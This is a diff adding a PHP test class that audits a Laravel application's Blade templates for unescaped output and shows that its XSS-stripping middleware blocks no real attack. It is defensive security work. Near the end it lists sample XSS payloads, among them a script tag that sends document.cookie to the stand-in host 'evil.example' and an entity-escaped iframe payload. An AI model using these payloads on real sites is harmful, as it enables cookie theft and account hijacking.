+        foreach ($skipped as $path) {
+            $withoutComments = (string) preg_replace(
+                '/\{\{--.*?--\}\}/s',
+                '',
+                (string) file_get_contents($this->root() . '/' . $path)
+            );
+
+            if (preg_match('/\{!!|<\?=|<\?php\s+echo\b/i', $withoutComments) === 1) {
+                $revealed[] = $path;
+            }
+        }
+
+        $this->assertSame([], $revealed,
+            'the pre-filter skipped a file whose comment-free source DOES hold a raw print: '
+            . implode(', ', $revealed));
+    }
+
+    // =============================================================================================
+    //  2. THE RATCHET -- both directions
+    // =============================================================================================
+
+    public function test_every_raw_print_is_safe_by_shape_or_named_in_the_inventory(): void
+    {
+        $unclassified = array_keys(array_diff_key(
+            Census::unsafeByShape($this->root(), $this->reader()),
+            self::INVENTORY
+        ));
+
+        $this->assertSame([], $unclassified,
+            "these raw prints are new and have no disposition. Read what each one prints and add it "
+            . "to INVENTORY with one of the eleven codes -- or, if it prints input, fix it:\n  "
+            . implode("\n  ", $unclassified));
+    }
+
+    public function test_every_inventory_entry_is_still_a_raw_print(): void
+    {
+        $gone = array_keys(array_diff_key(
+            self::INVENTORY,
+            Census::unsafeByShape($this->root(), $this->reader())
+        ));
+
+        $this->assertSame([], $gone,
+            "these entries no longer print raw -- either the site was fixed or it moved. Delete the "
+            . "entry; a census that keeps dead exceptions stops being a census:\n  "
+            . implode("\n  ", $gone));
+    }
+
+    public function test_every_disposition_used_is_one_of_the_eleven(): void
+    {
+        $unknown = array_values(array_unique(array_diff(
+            array_values(self::INVENTORY),
+            array_keys(self::DISPOSITIONS)
+        )));
+
+        $this->assertSame([], $unknown, 'an inventory entry carries a code DISPOSITIONS does not define');
+
+        $this->assertSame([], array_keys(array_diff_key(self::NOTES, self::INVENTORY)),
+            'a NOTES entry names a site the inventory does not');
+    }
+
+    public function test_the_totals_this_file_states_are_the_measured_ones(): void
+    {
+        $sites = Census::sites($this->root(), $this->reader());
+        $unsafe = Census::unsafeByShape($this->root(), $this->reader());
+
+        /*
+         * The two figures the docblock quotes. A duplicated figure is only safe if something checks
+         * it (CLAUDE.md §4), and these two are quoted three paragraphs above.
+         */
+        // 1357 -> 1358 ON INTEGRATION, 2026-11-30. This test arrived on `ws/p8-j48`, whose base
+        // predates the merge of `ws/p9-kyc` (998fa4a71, the J30 consent screen), so the figure was
+        // correct on the branch and one short against the integrated tree. The ratchet is what
+        // said so. The direction is the safe one and was checked rather than assumed:
+        // `resources/views/support_access/consent.blade.php` holds ZERO raw prints, which is why
+        // `scannableFiles` (497) and `sites` (2357) did NOT move and the disposition distribution
+        // is untouched -- a new Blade file carrying a raw print would have moved all three.
+        $this->assertSame(1358, count(Census::bladeFiles($this->root())),
+            'the number of Blade files changed. Update the docblock figure');
+        $this->assertSame(497, count(Census::scannableFiles($this->root())),
+            'the number of Blade files holding a raw print changed. Update the docblock figure');
+        $this->assertSame(2357, count($sites),
+            'the number of raw-print sites changed. Update the docblock figure and read the new ones');
+        $this->assertSame(378, count($unsafe),
+            'the number of sites needing a disposition changed. Update the docblock figure');
+        $this->assertSame(1979, count($sites) - count($unsafe), 'safe-by-shape vs named');
+
+        /*
+         * And the one safe shape whose figure is quoted: `Form::`/`Html::`. It carries four fifths
+         * of the census, so if that rule were wrong it would be the largest error available -- and
+         * a quoted figure that nothing checks is the shape CLAUDE.md §4 records drifting eleven
+         * times.
+         */
+        $byForm = 0;
+
+        foreach ($sites as $site) {
+            if (preg_match('~^(?:\\\\)?(?:Form|Html)::~', $site['expr']) === 1) {
+                $byForm++;
+            }
+        }
+
+        $this->assertSame(1883, $byForm, 'the Form::/Html:: figure quoted in the docblock has drifted');
+        $this->assertSame(count($unsafe), count(self::INVENTORY), 'inventory size vs measured size');
+
+        /*
+         * AND THE PROSE THAT REPEATS THEM, which until 2026-11-30 nothing checked. The comment
+         * eight lines above already claimed these figures were safe because they are "quoted three
+         * paragraphs above" -- but the assertions compare the MEASUREMENT to a literal, which says
+         * nothing about the sentence. A merge proved the gap: the Blade total went 1,357 -> 1,358
+         * and the integer assertion reddened while the docblock sentence and the owner-facing table
+         * in `docs/security/J43-OUTPUT-ESCAPING-CENSUS.md` both kept the stale figure silently.
+         * That is exactly CLAUDE.md's eleven-docblock hazard: a duplicated figure is only safe if
+         * something checks it.
+         *
+         * Scoped to the class docblock, NOT the whole file, because this method's own explanatory
+         * comment names the old figures -- a census that reads comments can be satisfied by prose
+         * about the thing it measures (CLAUDE.md §3, hit eight times).
+         */
+        $source   = file_get_contents(__FILE__);
+        $docblock = substr($source, 0, (int) strpos($source, 'final class'));
+        $report   = file_get_contents($this->root() . '/docs/security/J43-OUTPUT-ESCAPING-CENSUS.md');
+
+        foreach ([1358 => 'Blade files', 497 => 'holding a raw print', 2357 => 'raw-print sites', 378 => 'needing a disposition', 1979 => 'safe by shape'] as $figure => $what) {
+            $spelled = number_format($figure);
+
+            $this->assertStringContainsString($spelled, $docblock,
+                "the class docblock no longer quotes the measured figure {$spelled} ({$what})");
+            $this->assertStringContainsString($spelled, $report,
+                "docs/security/J43-OUTPUT-ESCAPING-CENSUS.md no longer quotes the measured figure {$spelled} ({$what})");
+        }
+
+        /*
+         * THE WHOLE DISTRIBUTION, not just the blocking half. `docs/security/`
+         * `J43-OUTPUT-ESCAPING-CENSUS.md` quotes these numbers to the owner, and a figure a
+         * document repeats is only safe if something checks it (CLAUDE.md §4). Asserted as one map
+         * so that re-dispositioning a site -- which is a judgement, not a measurement -- cannot
+         * happen quietly.
+         */
+        $byCode = array_count_values(array_values(self::INVENTORY));
+        ksort($byCode);
+
+        $this->assertSame(
+            ['C' => 60, 'E' => 44, 'F' => 10, 'J' => 30, 'L' => 30, 'M' => 65, 'R' => 19, 'S' => 15, 'T' => 71, 'V' => 34],
+            $byCode,
+            'the disposition distribution changed. If a site was re-dispositioned, say why in the '
+            . 'entry or in NOTES and update the J43 report, which quotes these figures'
+        );
+    }
+
+    // =============================================================================================
+    //  3. THE J43 VERDICT -- the sentence the owner's decision turns on
+    // =============================================================================================
+
+    /**
+     * THE ANSWER TO THE CENSUS'S QUESTION, as an exact set.
+     *
+     * While this is non-empty, *"every affected surface escapes on output"* is false and
+     * `App\Http\Middleware\XSS`'s strip may not be removed. The set is asserted in BOTH directions,
+     * so closing one of these sites fails this test and tells the next workstream that the
+     * precondition has moved -- which is the only way a precondition like this stays true.
+     */
+    public function test_the_surfaces_that_render_input_without_escaping_are_the_known_set(): void
+    {
+        $blocking = [];
+
+        foreach (self::INVENTORY as $key => $code) {
+            if (self::DISPOSITIONS[$code][1]) {
+                $blocking[$code][] = $key;
+            }
+        }
+
+        ksort($blocking);
+
+        $counts = array_map('count', $blocking);
+
+        $this->assertSame(
+            ['C' => 60, 'M' => 65, 'R' => 19],
+            $counts,
+            'the set of surfaces that render typed input without escaping it has changed. If it '
+            . 'GREW, something new prints input raw -- read it before anything else. If it SHRANK: '
+            . '`X` is already empty, so what is left is the rich-text feature (`R`), code the '
+            . 'merchant supplies on purpose (`C`) and the vendored modules (`M`). Those three need '
+            . 'an owner disposition, not a view edit; once they have one the strip can go and '
+            . 'GAP-370 can close.'
+        );
+
+        $this->assertNotSame([], $blocking,
+            'EVERY surface now escapes on output, so the J43 precondition is met: remove the strip '
+            . 'from App\\Http\\Middleware\\XSS, invert XssStripMutatesMerchantProseTest, and delete '
+            . 'the five ->withoutMiddleware(\'xss\') exemptions in routes/web.php');
+
+        $this->assertSame(144, array_sum($counts),
+            'the number of such sites changed; the J43 report and GAP-370 quote this figure');
+    }
+
+    /**
+     * EVERY DOCUMENT THAT QUOTES THE FIGURE QUOTES THE MEASURED ONE.
+     *
+     * The count of surfaces that render typed input without escaping it is the sentence J43 turns
+     * on, so it is repeated in five places: this file's own failure message, the sibling pin, the
+     * gap register's row, the owner decision package and the census report. **A duplicated figure
+     * is only safe if something checks it** -- CLAUDE.md §4 records eleven docblocks carrying a
+     * stale model-caching figure that nothing asserted, and this very figure was already stale once
+     * here: `XssStripMutatesMerchantProseTest` said 155 for an hour after four sinks closed.
+     *
+     * Keyed on the PHRASE and not on a line, and it reads the number that precedes the phrase, so
+     * rewording the sentence around it is free and changing the number is not.
+     */
+    public function test_every_document_that_quotes_the_figure_quotes_the_measured_one(): void
+    {
+        $measured = 0;
+
+        foreach (self::INVENTORY as $code) {
+            if (self::DISPOSITIONS[$code][1]) {
+                $measured++;
+            }
+        }
+
+        $quoting = [
+            'tests/Feature/Security/XssStripMutatesMerchantProseTest.php',
+            'docs/development/MASTER-PLAN-GAP-REGISTER.md',
+            'docs/development/OWNER-DECISION-PACKAGE.md',
+            'docs/security/J43-OUTPUT-ESCAPING-CENSUS.md',
+        ];
+
+        foreach ($quoting as $path) {
+            $text = (string) file_get_contents($this->root() . '/' . $path);
+
+            $found = preg_match_all(
+                '/(\d+)\D{0,24}?render(?:s|ing)? typed input without escaping/i',
+                str_replace(['**', '`'], '', $text),
+                $m
+            );
+
+            $this->assertGreaterThan(0, $found,
+                "{$path} no longer states the figure in the phrase this reads -- \"<n> ... render "
+                . 'typed input without escaping\". Either restore the phrase or remove this path '
+                . 'from the list, but do not leave an unchecked copy of the number behind.');
+
+            /*
+             * AND EVERY OCCURRENCE OF THE PHRASE CARRIES A NUMBER THIS READ. The pattern above
+             * allows at most 24 non-digit characters between the two, so a sentence that puts the
+             * figure further from the phrase would be skipped silently -- which is the shape of
+             * every census that stops looking at part of its subject and reports a clean result.
+             */
+            $this->assertSame(
+                preg_match_all('/render(?:s|ing)? typed input without escaping/i', $text),
+                $found,
+                "{$path} states the phrase more often than it states a number next to it, so one "
+                . 'copy of the figure is not being checked. Put the number within a couple of '
+                . 'words of the phrase.'
+            );
+
+            foreach ($m[1] as $quoted) {
+                $this->assertSame($measured, (int) $quoted,
+                    "{$path} says {$quoted} surfaces render typed input without escaping it; the "
+                    . "census measures {$measured}. Whichever is right, they have to agree -- this "
+                    . 'is the figure the J43 decision turns on.');
+            }
+        }
+    }
+
+    /**
+     * And the premise of the whole exercise: the strip is NOT what protects those surfaces.
+     *
+     * `XSS::STRIPPED_SUBSTRINGS` deletes the literal lowercase words `javascript` and `alert`
+     * (its two entity needles are dead code -- a decode runs first). So at any site above, a
+     * payload spelled without those two words reaches the page today, unchanged. The strip changes
+     * an attacker's spelling, not their capability -- which is why its removal is a data decision
+     * rather than a security regression, and why these sites are findings in their own right.
+     */
+    public function test_the_strip_blocks_none_of_the_payloads_those_surfaces_would_render(): void
+    {
+        $payloads = [
+            '<img src=x onerror=confirm(1)>',
+            '<svg onload=print()>',
+            '<a href="JavaScript:confirm(1)">x</a>',
+            '<script>fetch("//evil.example?c="+document.cookie)</script>',
+            '<img src=x onerror=Alert(1)>',
+        ];
+
+        foreach ($payloads as $payload) {
+            $this->assertSame(
+                $payload,
+                $this->asTheMiddlewareRewritesIt($payload),
+                'the strip now alters this payload, so the claim that it blocks nothing at the '
+                . 'unescaped sinks needs re-measuring'
+            );
+        }
+    }
+
+    /**
+     * AND ON ONE SHAPE IT IS WORSE THAN NOTHING: an ALREADY-ESCAPED payload comes out live.
+     *
+     * `handle()` runs `htmlspecialchars_decode()` BEFORE the strip, so a value that was safe text
+     * on the way in is stored as markup. At any `R`, `C`, `M` or `X` site above, that is the
+     * middleware named `XSS` manufacturing the injection rather than preventing one. It is the
+     * question GAP-370's amendment adds -- whether the decode belongs there at all -- and it is
+     * measured here so the answer is not an argument.
+     */
+    public function test_the_decode_turns_escaped_text_into_live_markup(): void
+    {
+        $this->assertSame(
+            '<iframe srcdoc="<script>confirm(1)</script>">',
+            $this->asTheMiddlewareRewritesIt('&lt;iframe srcdoc="&lt;script&gt;confirm(1)&lt;/script&gt;"&gt;'),
+            'the middleware no longer decodes entities before storing, so this amplification is '
+            . 'closed and GAP-370\'s second question is answered'
+        );
+
+        $this->assertSame(
+            '<script>(1)</script>',
+            $this->asTheMiddlewareRewritesIt('&lt;script&gt;alert(1)&lt;/script&gt;'),
+            'the measured value in GAP-370 has changed: an escaped script block came in and a '
+            . 'live one with the word `alert` deleted came out'
+        );
+    }
+
+    /**
+     * The sweep exactly as `XSS::handle()` applies it, through the real constant.
+     *
+     * Not a copy of the four substrings: `XssInputSanitizerProposalTest` records why the list is a
+     * constant -- a test that re-declares the thing it measures keeps passing after the thing
+     * changes.
+     */
+    private function asTheMiddlewareRewritesIt(string $value): string
+    {
+        return str_replace(
+            \App\Http\Middleware\XSS::STRIPPED_SUBSTRINGS,
+            '',
+            htmlspecialchars_decode($value)
+        );
+    }
+}
